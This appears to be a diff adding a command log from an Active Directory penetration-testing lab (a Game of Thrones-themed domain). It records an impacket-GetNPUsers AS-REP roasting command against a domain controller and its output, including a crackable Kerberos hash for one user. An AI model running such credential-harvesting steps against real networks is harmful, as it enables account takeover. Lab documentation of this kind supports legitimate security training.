@@ -1,0 +1,18 @@
+# 2026-06-27T05:46:41-10:00
+# phase: 4.2_initial-access
+# tag:   02_asreproast-north
+# command: impacket-GetNPUsers -dc-ip 192.168.56.11 -no-pass -usersfile /home/kali/Desktop/GOAD-DOC/4.2_initial-access/_wordlists/users_north.txt north.sevenkingdoms.local/
+---
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[-] User Administrator doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User eddard.stark doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User catelyn.stark doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User robb.stark doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User sansa.stark doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User arya.stark doesn't have UF_DONT_REQUIRE_PREAUTH set
+$krb5asrep$23$brandon.stark@NORTH.SEVENKINGDOMS.LOCAL:ec8ec06d6fa817f9d4c4c820566b5fc9$c7c6b5b75ed51f6f7c1d16c496a15f8aa0a3e7337f1d806818f7b9529128aa102dc757c00f040a048d90333a698a0c05b22133646e9428c0072ad6695c3d0bb813248ed3ce0482495f6515bd00e9fab998dc3a59582927653e425872645f304ba20fb24f812cf718a24d72b6606f603ded08bb9b3219492ed5af7e65e0a752b0d5e570bfc43971c2ee1ae8710a38ba5b5c8ed87a6280ee046c0740b4559e9b3624fc017f73bf13764dfec5ac28ad9a00da7eed684a7abc456578d0812a2fa5e7384ce5953127962c8af40797c355f42ac9dda3b29f5d67bd23a70fb8ee57acc0de0d73ce572830c4b333cd794849885f2a37650ab53334eea88bd2d73768fe379398600ebdf3
+[-] User jon.snow doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User samwell.tarly doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User hodor doesn't have UF_DONT_REQUIRE_PREAUTH set
+[-] User sql_svc doesn't have UF_DONT_REQUIRE_PREAUTH set
